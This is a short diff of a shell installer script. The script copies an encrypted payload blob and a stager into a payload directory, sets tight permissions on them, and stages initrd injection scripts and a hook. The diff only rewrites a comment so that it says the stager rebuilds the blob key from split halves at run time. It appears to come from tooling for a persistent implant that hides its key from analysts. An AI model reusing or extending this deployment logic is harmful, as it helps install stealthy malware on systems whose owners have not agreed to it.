@@ -105,8 +105,9 @@ if [ "$USE_SYSTEMD" = "1" ]; then
     cp "$RELEASE_DIR/blob.bin" "$PAYLOAD_DIR/blob.bin" || { echo "[!] payload copy failed"; exit 1; }
     cp "$RELEASE_DIR/stager"   "$PAYLOAD_DIR/stager"   || { echo "[!] stager copy failed"; exit 1; }
     [ -f "$PAYLOAD_DIR/blob.bin" ] && [ -f "$PAYLOAD_DIR/stager" ] || { echo "[!] payload incomplete"; exit 1; }
-    # The stager carries the blob key in .rodata: a world-readable stager
-    # plus a world-readable blob hands the module to any local user.
+    # The stager reconstructs the blob key from split halves at run time:
+    # a world-readable stager plus a world-readable blob hands the module
+    # to any local user.
     chmod 700 "$PAYLOAD_DIR/stager" || { echo "[!] chmod failed"; exit 1; }
     chmod 600 "$PAYLOAD_DIR/blob.bin" || { echo "[!] chmod failed"; exit 1; }
 
@@ -215,8 +216,9 @@ cp "$SELF_DIR/strip_initrd.sh"  "$PAYLOAD_DIR/strip_initrd.sh"  || exit 1
 cp "$SELF_DIR/initrd_hook"      "$PAYLOAD_DIR/initrd_hook"      || exit 1
 chmod 755 "$PAYLOAD_DIR/inject_initrd.sh" "$PAYLOAD_DIR/strip_initrd.sh" \
     "$PAYLOAD_DIR/cpio_edit.py" "$PAYLOAD_DIR/initrd_inject.py" || exit 1
-# The stager carries the blob key in .rodata: a world-readable stager plus a
-# world-readable blob hands the module to any local user.
+# The stager reconstructs the blob key from split halves at run time: a
+# world-readable stager plus a world-readable blob hands the module to any
+# local user.
 chmod 600 "$PAYLOAD_DIR/blob.bin" || { echo "[!] chmod blob failed"; exit 1; }
 chmod 700 "$PAYLOAD_DIR/stager"   || { echo "[!] chmod stager failed"; exit 1; }
 [ -f "$PAYLOAD_DIR/blob.bin" ] && [ -f "$PAYLOAD_DIR/stager" ] || { echo "[!] payload incomplete"; exit 1; }
